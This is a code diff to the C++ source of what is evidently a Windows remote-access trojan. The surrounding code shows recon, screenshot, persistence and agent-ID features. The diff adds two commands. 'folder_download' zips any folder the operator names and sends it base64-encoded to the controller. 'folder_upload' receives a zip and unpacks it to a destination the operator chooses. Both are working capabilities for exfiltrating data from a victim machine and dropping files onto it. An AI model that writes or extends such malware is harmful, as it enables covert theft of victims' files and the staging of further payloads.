@@ -7,6 +7,7 @@
 #include "recon.h"
 #include "screenshot.h"
 #include "file_transfer.h"
+#include "folder_transfer.h"
 #include "persist.h"
 #include "logger.h"
 #include <windows.h>
@@ -123,6 +124,38 @@ int main(int argc, char** argv) {
                         std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"shot_" + agent_id + ".bmp\",\"output\":\"screenshot\"}";
                         net.send_frame(resp);
                         continue;
+                    } else if (mode == "folder_download") {
+                        if (debug) std::cout << "[folder] " << cmd << std::endl;
+                        auto zip = zip_folder(cmd);
+                        if (zip.empty()) {
+                            out = "folder zip failed: " + cmd;
+                        } else {
+                            auto b64 = download_file_b64(zip);
+                            DeleteFileA(zip.c_str());
+                            if (b64.empty()) out = "folder send failed";
+                            else {
+                                std::string fname = cmd;
+                                auto slash = fname.find_last_of("\\/");
+                                if (slash != std::string::npos) fname = fname.substr(slash + 1);
+                                if (fname.empty()) fname = "folder";
+                                std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"" + json_escape(fname) + ".zip\",\"output\":\"folder_download\"}";
+                                net.send_frame(resp);
+                                continue;
+                            }
+                        }
+                    } else if (mode == "folder_upload") {
+                        auto chunk = extract_str(frame, "chunk_b64");
+                        auto dest = extract_str(frame, "filename");
+                        if (dest.empty()) dest = cmd;
+                        char tmp[MAX_PATH]{};
+                        GetTempPathA(MAX_PATH, tmp);
+                        std::string zpath = std::string(tmp) + "up_" + std::to_string(GetTickCount()) + ".zip";
+                        bool ok = upload_chunk(zpath, chunk, false);
+                        if (ok) {
+                            ok = unzip_to(zpath, dest);
+                            DeleteFileA(zpath.c_str());
+                        }
+                        out = ok ? ("folder upload ok: " + dest) : ("folder upload failed: " + dest);
                     } else if (mode == "download") {
                         if (debug) std::cout << "[download] path=[" << cmd << "]" << std::endl;
                         auto b64 = download_file_b64(cmd);
